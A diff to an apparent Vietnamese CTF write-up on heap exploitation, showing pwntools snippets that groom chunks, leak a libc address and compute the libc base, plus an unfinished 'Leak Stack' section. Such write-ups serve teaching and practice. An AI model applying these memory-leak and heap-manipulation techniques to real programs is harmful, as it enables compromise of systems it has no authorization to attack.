@@ -154,9 +154,9 @@ for i in range(8):
     p.sendafter(b'manufacturer:',b'B'*0x18)
 ```
 
-<img width="937" height="395" alt="image" src="https://github.com/user-attachments/assets/0fba1aa8-be8f-4a14-82a8-e75bd3f78b3c" />
+<img width="932" height="567" alt="image" src="https://github.com/user-attachments/assets/9bc5c011-bdde-4ce5-8fc7-6bf11ccf6be4" />
 
-Các giờ đây thì chunk 0x110 đã bị tách ra chỉ còn chunk `products[8]` nằm trong unsoted bins để ta leak.
+Các giờ đây thì chunk 0x110 đã bị tách ra chỉ còn chunk `products[8]` nằm trong small bins để ta leak.
 
 - Script:
 ```py
@@ -167,4 +167,10 @@ libc_leak=u64(p.recv(6)+b'\x00\x00')
 libc.address=libc_leak-0x21ad20
 log.info('libc.address: '+hex(libc.address))
 ```
+
+## Leak Stack
+
+Để leak được stack qua tcache bins thì có thể thực hiện theo các bước:
+
+Fake chunk -> 
 
